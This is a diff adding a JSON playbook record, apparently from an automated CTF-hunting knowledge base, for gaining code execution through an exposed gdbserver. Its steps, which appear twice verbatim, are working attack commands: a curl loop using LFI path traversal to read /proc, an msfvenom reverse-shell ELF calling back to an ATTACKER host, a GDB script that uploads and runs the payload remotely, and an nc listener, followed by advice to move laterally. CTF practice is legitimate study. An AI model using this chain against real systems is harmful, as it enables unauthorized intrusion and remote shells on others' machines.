@@ -1,0 +1,342 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "linux-gdbserver-remote-code-execution",
+  "technique_id": "TECH-43FE6BE260BF2DF5",
+  "name": "gdbserver Remote Code Execution",
+  "category": "misc",
+  "schema_category": "",
+  "subcategory": "remote_debugging",
+  "platform": "Linux CTF / exposed gdbserver",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "gdb",
+    "gdbserver",
+    "Linux",
+    "msfvenom"
+  ],
+  "description": "An exposed gdbserver accepts GDB remote connections. Upload a reverse-shell ELF with remote put, set it as the remote exec-file, and run it. The payload executes as the gdbserver user. Configure GDB to avoid slow remote symbol/library reads.",
+  "concept": "Turn an exposed gdbserver into a shell as the gdbserver user.",
+  "objective": "Turn an exposed gdbserver into a shell as the gdbserver user.",
+  "prerequisites": [],
+  "indicators": [
+    "unusual open port such as 6048",
+    "/proc/*/comm shows gdbserver",
+    "LFI/process enumeration reveals gdbserver and its port",
+    "target binary is a small placeholder program"
+  ],
+  "flag_method": {
+    "method": "Use the shell to read user files or pivot to the next user.",
+    "location": "Target filesystem",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "gdbserver often runs as a normal service user; its shell is that user.",
+    "Set sysroot / and auto-solib-add off to stop GDB from hanging on remote libraries.",
+    "remote put writes a local file to the target; set remote exec-file selects it for run.",
+    "PrependFork lets the reverse shell survive gdb exiting."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on Airplane: LFI found gdbserver on 6048 as hudson; GDB remote put/run returned a hudson shell on the listener.",
+    "evidence": "Listener showed uid=1001(hudson) after running the uploaded ELF.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T17:06:12.724814+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on Airplane: LFI found gdbserver on 6048 as hudson; GDB remote put/run returned a hudson shell on the listener. Listener showed uid=1001(hudson) after running the uploaded ELF.",
+  "when": {
+    "signals": [
+      "gdbserver exposed on the network",
+      "process enumeration shows /usr/bin/gdbserver",
+      "need initial foothold from a web LFI"
+    ],
+    "services": [
+      "gdb"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "find",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Find gdbserver and its port",
+      "action": "Use LFI/proc enumeration to read /proc/*/comm and /proc/*/cmdline. Locate gdbserver, its listening port, and the target binary/user.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "for pid in $(seq 1 1200); do curl -s 'http://TARGET/?page=../../../../proc/'$pid'/comm'; done",
+      "commands": [
+        {
+          "shell": "for pid in $(seq 1 1200); do curl -s 'http://TARGET/?page=../../../../proc/'$pid'/comm'; done",
+          "description": "",
+          "expected": "gdbserver command line such as '/usr/bin/gdbserver 0.0.0.0:6048 airplane'."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "gdbserver command line such as '/usr/bin/gdbserver 0.0.0.0:6048 airplane'.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use /proc/net/tcp to map the listening port and UID.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "payload",
+      "order": 2,
+      "phase": "setup",
+      "title": "Build a reverse-shell ELF",
+      "action": "Generate an x86_64 Linux reverse shell. PrependFork helps the payload survive gdb exit.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER LPORT=4444 PrependFork=true -f elf -o shell.elf",
+      "commands": [
+        {
+          "shell": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER LPORT=4444 PrependFork=true -f elf -o shell.elf",
+          "description": "",
+          "expected": "A small static ELF."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A small static ELF.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Compile a minimal C reverse shell with gcc.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "gdb",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Upload and run through GDB",
+      "action": "Connect with GDB, disable remote library loading to avoid hangs, upload the payload, set it as the remote exec-file, and run.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "set pagination off\nset confirm off\nset sysroot /\nset auto-solib-add off\nset debug-file-directory /nonexistent\ntarget extended-remote TARGET:6048\nremote put /local/shell.elf /tmp/shell.elf\nset remote exec-file /tmp/shell.elf\nrun",
+      "language": "text",
+      "tool": "",
+      "expected": "The target connects back to the listener as the gdbserver user.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try a different /tmp path, start the listener first, or use target remote instead of extended-remote.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "catch",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Catch and use the shell",
+      "action": "Keep the listener open; PrependFork lets the child survive gdb exit. Use the shell to enumerate SUID binaries and move laterally.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nc -lvnp 4444",
+      "commands": [
+        {
+          "shell": "nc -lvnp 4444",
+          "description": "",
+          "expected": "A shell as the gdbserver user (e.g., hudson)."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A shell as the gdbserver user (e.g., hudson).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Re-run the payload if the connection dies; check gdb's remote put output.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "find",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Find gdbserver and its port",
+      "action": "Use LFI/proc enumeration to read /proc/*/comm and /proc/*/cmdline. Locate gdbserver, its listening port, and the target binary/user.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "for pid in $(seq 1 1200); do curl -s 'http://TARGET/?page=../../../../proc/'$pid'/comm'; done",
+      "commands": [
+        {
+          "shell": "for pid in $(seq 1 1200); do curl -s 'http://TARGET/?page=../../../../proc/'$pid'/comm'; done",
+          "description": "",
+          "expected": "gdbserver command line such as '/usr/bin/gdbserver 0.0.0.0:6048 airplane'."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "gdbserver command line such as '/usr/bin/gdbserver 0.0.0.0:6048 airplane'.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use /proc/net/tcp to map the listening port and UID.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "payload",
+      "order": 2,
+      "phase": "setup",
+      "title": "Build a reverse-shell ELF",
+      "action": "Generate an x86_64 Linux reverse shell. PrependFork helps the payload survive gdb exit.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER LPORT=4444 PrependFork=true -f elf -o shell.elf",
+      "commands": [
+        {
+          "shell": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER LPORT=4444 PrependFork=true -f elf -o shell.elf",
+          "description": "",
+          "expected": "A small static ELF."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A small static ELF.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Compile a minimal C reverse shell with gcc.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "gdb",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Upload and run through GDB",
+      "action": "Connect with GDB, disable remote library loading to avoid hangs, upload the payload, set it as the remote exec-file, and run.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "set pagination off\nset confirm off\nset sysroot /\nset auto-solib-add off\nset debug-file-directory /nonexistent\ntarget extended-remote TARGET:6048\nremote put /local/shell.elf /tmp/shell.elf\nset remote exec-file /tmp/shell.elf\nrun",
+      "language": "text",
+      "tool": "",
+      "expected": "The target connects back to the listener as the gdbserver user.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try a different /tmp path, start the listener first, or use target remote instead of extended-remote.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "catch",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Catch and use the shell",
+      "action": "Keep the listener open; PrependFork lets the child survive gdb exit. Use the shell to enumerate SUID binaries and move laterally.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nc -lvnp 4444",
+      "commands": [
+        {
+          "shell": "nc -lvnp 4444",
+          "description": "",
+          "expected": "A shell as the gdbserver user (e.g., hudson)."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A shell as the gdbserver user (e.g., hudson).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Re-run the payload if the connection dies; check gdb's remote put output.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "gdb",
+    "gdbserver",
+    "msfvenom",
+    "nc"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T17:06:12.725536+00:00",
+  "updated_at": "2026-12-02T17:06:12.749025+00:00"
+}
